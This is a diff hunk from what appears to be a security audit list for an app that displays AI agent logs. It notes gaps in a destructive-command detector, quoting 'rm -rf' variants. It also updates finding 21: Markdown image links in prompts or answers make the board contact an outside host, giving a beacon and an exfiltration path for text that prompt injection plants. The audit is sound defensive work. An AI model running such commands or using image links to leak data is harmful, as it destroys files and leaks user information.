@@ -276,7 +276,8 @@ check before fixing). Nothing here was seen in the app. The smaller ones are at 
   Not in it (reported): `rm -rf ../..` and `rm -rf ./*` are weaker than `rm -rf ..` and
   `*`; a heredoc's body is read as commands (a script written with `cat <<EOF` that
   holds `rm -rf` is flagged though nothing runs).
-- **21. The messages pane loads images named in the log (read).** `panes/messages/index.tsx`
+- **21. The messages pane loads images named in the log (proved; fixed in code
+  2026-12-22: an image is drawn as "[image: alt · address]").** `panes/messages/index.tsx`
   draws Markdown with only links overridden, and the board has no content security policy
   (changes.md B13), so `![x](https://host/p?d=…)` in a prompt or an answer makes the board
   request that host when the row is drawn: a beacon, and a way out for text an injected
